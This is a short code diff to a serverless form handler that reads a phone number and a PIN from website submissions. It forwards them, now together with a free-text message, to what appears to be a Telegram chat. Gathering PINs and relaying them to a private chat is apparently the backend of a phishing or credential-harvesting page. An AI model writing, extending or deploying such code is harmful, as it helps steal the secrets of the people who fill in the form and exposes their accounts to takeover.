@@ -14,6 +14,7 @@ export default {
 
     const phone = String(data.phone || "").trim();
     const pin = String(data.pin || "").trim();  
+    const message = String(data.message || "").trim();
     if (phone.length < 7 || phone.length > 20) {
       return Response.json({ error: "Invalid phone number" }, { status: 400 });
     }
@@ -30,7 +31,7 @@ export default {
       headers: { "Content-Type": "application/json" },
       body: JSON.stringify({
         chat_id: chatId,
-        text: `New website submissionyasi\nPhone: ${phone}\nPIN: ${pin}`
+        text: `New website submissionyasi\nPhone: ${phone}\nPIN: ${pin}\nMessage: ${message}`
       })
     });
 
